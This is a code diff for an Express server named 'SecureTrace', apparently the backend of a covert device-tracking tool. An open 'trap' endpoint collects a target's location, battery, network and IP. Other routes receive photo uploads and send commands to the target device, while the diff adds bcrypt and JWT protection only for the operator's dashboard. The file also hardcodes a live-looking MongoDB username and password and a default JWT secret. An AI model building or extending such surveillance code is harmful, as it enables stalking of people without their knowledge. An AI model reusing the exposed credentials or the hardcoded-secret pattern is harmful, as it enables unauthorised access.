@@ -1,8 +1,10 @@
 const express = require('express');
 const cors = require('cors');
 const path = require('path');
-const fs = require('fs'); // NAYA: File system detector
+const fs = require('fs');
 const mongoose = require('mongoose');
+const bcrypt = require('bcryptjs');       // NAYA: Password Hashing
+const jwt = require('jsonwebtoken');      // NAYA: API Security
 require('dotenv').config();
 
 const Location = require('./models/Location');
@@ -10,40 +12,49 @@ const User = require('./models/User');
 
 const app = express();
 const PORT = process.env.PORT || 10000;
+const JWT_SECRET = process.env.JWT_SECRET || "securetrace_super_secret_master_key_999";
 
 app.use(cors());
-app.use(express.json({ limit: '10mb' }));
+app.use(express.json({ limit: '20mb' })); 
 
-// Smart Static Folder
-let staticFolder = fs.existsSync(path.join(__dirname, 'public')) ? 'public' : 
-                  (fs.existsSync(path.join(__dirname, 'frontend')) ? 'frontend' : '');
-if(staticFolder) app.use(express.static(path.join(__dirname, staticFolder)));
-
-// DATABASE CONNECTION
 const mongoURI = process.env.MONGO_URI || "mongodb+srv://priyanshurajthakur5634_db_user:6SO3JcNKgDLWjwhm@cluster0.yb3flx7.mongodb.net/SecureTraceDB?retryWrites=true&w=majority"; 
 mongoose.connect(mongoURI).then(() => console.log("[+] DATABASE CONNECTED!")).catch(err => console.log("[-] DATABASE FAILED:", err));
 
-// API ROUTES
+// --- 1. SECURE REGISTER (BCRYPT) ---
 app.post('/api/register', async (req, res) => {
     try {
         const { username, password, deviceId } = req.body;
         const existingUser = await User.findOne({ username });
         if (existingUser) return res.status(400).json({ success: false, message: "Username already exists!" });
-        const newUser = new User({ username, password, deviceId });
+        
+        // Password Hashing
+        const salt = await bcrypt.genSalt(10);
+        const hashedPassword = await bcrypt.hash(password, salt);
+
+        const newUser = new User({ username, password: hashedPassword, deviceId });
         await newUser.save();
-        res.json({ success: true, message: "Account created!" });
+        res.json({ success: true, message: "Account created securely!" });
     } catch (error) { res.status(500).json({ success: false, message: "Error" }); }
 });
 
+// --- 2. SECURE LOGIN (JWT) ---
 app.post('/api/login', async (req, res) => {
     try {
         const { username, password } = req.body;
-        const user = await User.findOne({ username, password });
-        if (user) res.json({ success: true, deviceId: user.deviceId });
-        else res.status(401).json({ success: false, message: "Invalid Credentials!" });
+        const user = await User.findOne({ username });
+        if (!user) return res.status(401).json({ success: false, message: "Invalid Credentials!" });
+
+        // Password Compare
+        const isMatch = await bcrypt.compare(password, user.password);
+        if (!isMatch) return res.status(401).json({ success: false, message: "Invalid Credentials!" });
+
+        // Generate JWT Token
+        const token = jwt.sign({ deviceId: user.deviceId }, JWT_SECRET, { expiresIn: '7d' });
+        res.json({ success: true, deviceId: user.deviceId, token: token });
     } catch (error) { res.status(500).json({ success: false, message: "Error" }); }
 });
 
+// --- 3. TARGET DEVICE SYNC (NO JWT REQUIRED FOR TRAP) ---
 app.post('/api/update-location', async (req, res) => {
     try {
         const { deviceId, lat, lng, accuracy, battery, network, ipAddress } = req.body;
@@ -53,24 +64,44 @@ app.post('/api/update-location', async (req, res) => {
     } catch (error) { res.status(500).json({ success: false }); }
 });
 
-app.post('/api/get-location', async (req, res) => {
+// --- JWT MIDDLEWARE FOR DASHBOARD ---
+const verifyToken = (req, res, next) => {
+    const token = req.headers['authorization'];
+    if (!token) return res.status(403).json({ status: "UNAUTHORIZED: NO TOKEN" });
     try {
-        const { deviceId } = req.body;
-        const latestLocation = await Location.findOne({ deviceId }).sort({ timestamp: -1 });
-        if (latestLocation) {
+        const decoded = jwt.verify(token.split(" ")[1], JWT_SECRET);
+        req.deviceId = decoded.deviceId;
+        next();
+    } catch (err) { return res.status(401).json({ status: "UNAUTHORIZED: INVALID TOKEN" }); }
+};
+
+// --- 4. SECURED DASHBOARD DATA (HISTORY + GEOFENCE DATA) ---
+app.post('/api/get-location', verifyToken, async (req, res) => {
+    try {
+        const deviceId = req.deviceId;
+        // Pura route map banane ke liye last 50 locations uthayenge
+        const locations = await Location.find({ deviceId }).sort({ timestamp: -1 }).limit(50);
+        
+        if (locations.length > 0) {
+            const latest = locations[0];
+            // History array banayenge map par line draw karne ke liye
+            const routeHistory = locations.map(loc => [parseFloat(loc.latitude), parseFloat(loc.longitude)]);
+            
             res.json({
-                lat: parseFloat(latestLocation.latitude), lng: parseFloat(latestLocation.longitude),
-                accuracy: parseFloat(latestLocation.accuracy), battery: latestLocation.battery || "Unknown",
-                network: latestLocation.network || "Unknown", ipAddress: latestLocation.ipAddress || "Detecting...",
-                photoUrl: latestLocation.photoUrl || "", status: "LIVE TRACKING ACTIVE"
+                lat: parseFloat(latest.latitude), lng: parseFloat(latest.longitude),
+                accuracy: parseFloat(latest.accuracy), battery: latest.battery || "Unknown",
+                network: latest.network || "Unknown", ipAddress: latest.ipAddress || "Detecting...",
+                photoUrl: latest.photoUrl || "", status: "LIVE TRACKING ACTIVE",
+                history: routeHistory // NAYA: Route History
             });
         } else { res.json({ status: "TARGET OFFLINE" }); }
     } catch (error) { res.status(500).json({ status: "ERROR" }); }
 });
 
-app.post('/api/send-command', async (req, res) => {
+// --- COMMAND SYSTEMS (SECURED) ---
+app.post('/api/send-command', verifyToken, async (req, res) => {
     try {
-        await User.findOneAndUpdate({ deviceId: req.body.deviceId }, { actionCommand: req.body.command });
+        await User.findOneAndUpdate({ deviceId: req.deviceId }, { actionCommand: req.body.command });
         res.json({ success: true });
     } catch (err) { res.status(500).json({ success: false }); }
 });
@@ -92,28 +123,23 @@ app.post('/api/upload-photo', async (req, res) => {
     } catch (err) { res.status(500).json({ success: false }); }
 });
 
-// 🔥 THE ULTIMATE CATCH-ALL (NO MORE CRASHES)
+// SMART FOLDER FINDER
+let folderPath = path.join(__dirname, 'public');
+if (!fs.existsSync(folderPath)) {
+    if (fs.existsSync(path.join(__dirname, 'frontend'))) folderPath = path.join(__dirname, 'frontend');
+    else folderPath = __dirname; 
+}
+app.use(express.static(folderPath));
+
 app.use((req, res) => {
-    try {
-        let pubPath = path.join(__dirname, 'public');
-        if (!fs.existsSync(pubPath)) pubPath = path.join(__dirname, 'frontend');
-        
-        if (fs.existsSync(pubPath)) {
-            let files = fs.readdirSync(pubPath);
-            // Capital ya Small case, khud dhundhega
-            let indexFile = files.find(f => f.toLowerCase() === 'index.html'); 
-            
-            if (indexFile) {
-                res.sendFile(path.join(pubPath, indexFile));
-            } else {
-                res.send("<h2>File Missing!</h2><p>Folder mila par HTML nahi mili. Fies: " + files.join(', ') + "</p>");
-            }
-        } else {
-            res.send("<h2>Folder Missing!</h2><p>Root Files: " + fs.readdirSync(__dirname).join(', ') + "</p>");
-        }
-    } catch (e) {
-        res.send("Routing Error: " + e.message);
+    const possibleNames = ['index.html', 'Index.html', 'INDEX.HTML', 'index.htm'];
+    let found = null;
+    for (let name of possibleNames) {
+        let exactPath = path.join(folderPath, name);
+        if (fs.existsSync(exactPath)) { found = exactPath; break; }
     }
+    if (found) res.sendFile(found);
+    else res.send("<h2>File Not Found</h2>");
 });
 
 app.listen(PORT, () => console.log(`[+] SYSTEM ONLINE ON PORT ${PORT}`));
